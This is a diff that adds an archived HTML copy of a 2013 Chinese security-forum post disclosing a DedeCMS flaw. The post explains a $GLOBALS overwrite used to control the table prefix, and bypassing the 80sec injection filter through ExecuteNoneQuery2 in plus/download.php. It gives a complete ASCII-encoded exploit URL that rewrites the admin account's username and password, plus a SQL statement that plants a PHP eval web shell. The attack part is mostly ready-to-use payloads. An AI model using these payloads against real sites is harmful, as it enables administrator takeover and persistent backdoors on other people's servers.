@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>dedecms最新版本修改任意管理员漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>dedecms最新版本修改任意管理员漏洞</h1>
+
+<div class="meta">
+
+作者：imspider
+
+<br>
+
+发布时间：2013-06-07 13:55:54
+
+<br>
+
+浏览：13995
+
+&nbsp;&nbsp;
+
+评论：137
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">dedecms最新版本修改任意管理员漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-06-07 13:55:54</span>
+<span class="meta_comments"><a href="articles-23071.html#comments">137</a></span>
+                        <span class="meta_author"><a href="members-profile-5561.html" title="imspider" rel="author" class="article-meta-data"><i class="fa fa-user"></i>imspider</a></span>
+                        <span class="meta_eyes">13995</span>
+                        <span class="meta_thumbs_up">25</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+此漏洞无视gpc转义，过80sec注入防御。<br>
+<br>
+起因是全局变量$GLOBALS可以被任意修改，随便看了下，漏洞一堆，我只找了一处。<br>
+<br>
+include/dedesql.class.php<div id="code0"><pre><code class="php">if(isset($GLOBALS['arrs1'])) <br>
+{<br>
+&nbsp; &nbsp; $v1 = $v2 = '';<br>
+&nbsp; &nbsp; for($i=0;isset($arrs1[$i]);$i++)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$v1 .= chr($arrs1[$i]);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; for($i=0;isset($arrs2[$i]);$i++)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$v2 .= chr($arrs2[$i]);&nbsp; &nbsp;//解码ascii<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; $GLOBALS[$v1] .= $v2; //注意这里不是覆盖，是+<br>
+}</code></pre></div><div id="code1"><pre><code class="php">&nbsp; &nbsp; function SetQuery($sql)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$prefix="#@__";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$sql = str_replace($prefix,$GLOBALS['cfg_dbprefix'],$sql);&nbsp;&nbsp;//看到这里无话可说<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$this-&gt;queryString = $sql;<br>
+&nbsp; &nbsp; }</code></pre></div>另外说下绕过80sec防注入的方法。<br>
+同一文件中，有两个执行SQL的函数。ExecuteNoneQuery和ExecuteNoneQuery2<br>
+而用ExecuteNoneQuery2执行SQL并没有防注入，于是随便找个用ExecuteNoneQuery2执行的文件。<br>
+<br>
+plus/download.php<div id="code2"><pre><code class="php">else if($open==1)<br>
+{<br>
+&nbsp; &nbsp; $id = isset($id) &amp;&amp; is_numeric($id) ? $id : 0;<br>
+&nbsp; &nbsp; $link = base64_decode(urldecode($link));<br>
+&nbsp; &nbsp; $hash = md5($link);<br>
+//这里的#@_是可以控制的<br>
+&nbsp; &nbsp; $rs = $dsql-&gt;ExecuteNoneQuery2("UPDATE `#@__downloads` SET downloads = downloads + 1 WHERE hash='$hash' ");<br>
+&nbsp; &nbsp; if($rs &lt;= 0)<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$query = " INSERT INTO `#@__downloads`(`hash`,`id`,`downloads`) VALUES('$hash','$id',1); ";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$dsql-&gt;ExecNoneQuery($query);<br>
+&nbsp; &nbsp; }<br>
+&nbsp; &nbsp; header("location:$link");<br>
+&nbsp; &nbsp; exit();<br>
+}</code></pre></div>构造SQL语句 (提交的时候用ascii加密，程序会帮我们自动解密的，所以无视gpc)：<br>
+admin` SET `userid`='spider', `pwd`='f297a57a5a743894a0e4' where id=1 #<br>
+完整SQL语句:<br>
+UPDATE `dede_admin` SET `userid`='spider', `pwd`='f297a57a5a743894a0e4' where id=1 #_downloads` SET downloads = downloads + 1 WHERE hash='$hash' <br>
+<br>
+EXP:<br>
+http://localhost/plus/download.php?open=1&amp;arrs1[]=99&amp;arrs1[]=102&amp;arrs1[]=103&amp;arrs1[]=95&amp;arrs1[]=100&amp;arrs1[]=98&amp;arrs1[]=112&amp;arrs1[]=114&amp;arrs1[]=101&amp;arrs1[]=102&amp;arrs1[]=105&amp;arrs1[]=120&amp;arrs2[]=97&amp;arrs2[]=100&amp;arrs2[]=109&amp;arrs2[]=105&amp;arrs2[]=110&amp;arrs2[]=96&amp;arrs2[]=32&amp;arrs2[]=83&amp;arrs2[]=69&amp;arrs2[]=84&amp;arrs2[]=32&amp;arrs2[]=96&amp;arrs2[]=117&amp;arrs2[]=115&amp;arrs2[]=101&amp;arrs2[]=114&amp;arrs2[]=105&amp;arrs2[]=100&amp;arrs2[]=96&amp;arrs2[]=61&amp;arrs2[]=39&amp;arrs2[]=115&amp;arrs2[]=112&amp;arrs2[]=105&amp;arrs2[]=100&amp;arrs2[]=101&amp;arrs2[]=114&amp;arrs2[]=39&amp;arrs2[]=44&amp;arrs2[]=32&amp;arrs2[]=96&amp;arrs2[]=112&amp;arrs2[]=119&amp;arrs2[]=100&amp;arrs2[]=96&amp;arrs2[]=61&amp;arrs2[]=39&amp;arrs2[]=102&amp;arrs2[]=50&amp;arrs2[]=57&amp;arrs2[]=55&amp;arrs2[]=97&amp;arrs2[]=53&amp;arrs2[]=55&amp;arrs2[]=97&amp;arrs2[]=53&amp;arrs2[]=97&amp;arrs2[]=55&amp;arrs2[]=52&amp;arrs2[]=51&amp;arrs2[]=56&amp;arrs2[]=57&amp;arrs2[]=52&amp;arrs2[]=97&amp;arrs2[]=48&amp;arrs2[]=101&amp;arrs2[]=52&amp;arrs2[]=39&amp;arrs2[]=32&amp;arrs2[]=119&amp;arrs2[]=104&amp;arrs2[]=101&amp;arrs2[]=114&amp;arrs2[]=101&amp;arrs2[]=32&amp;arrs2[]=105&amp;arrs2[]=100&amp;arrs2[]=61&amp;arrs2[]=49&amp;arrs2[]=32&amp;arrs2[]=35<br>
+<br>
+如果不出问题，后台登录用户spider密码admin<br>
+漏洞真的不止一处，各种包含，远程代码执行，很多，列位慢慢研究。<br>
+<br>
+<font color="Red"><font size="5">如果找不到后台，参见以前修改数据库直接拿SHELL的方法</font></font><br>
+UPDATE `dede_mytag` SET `normbody` = '{dede:php}file_put_contents(''spider.php'',''&lt;?php eval($_POST[spider]);?&gt;'');{/dede:php}' WHERE `aid` =1 LIMIT 1 ;<br>
+<br>
+<font color="Red"><font size="5">再补充，其他博客上getshell的方法都属于鸡肋，真正通杀getshell的方法暂不公布，大家有能力自己研究，不要再来问我，谢谢。</font></font></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5561.html"><span>imspider</span></a><span class="posts">篇文章</span><span class="posts">篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
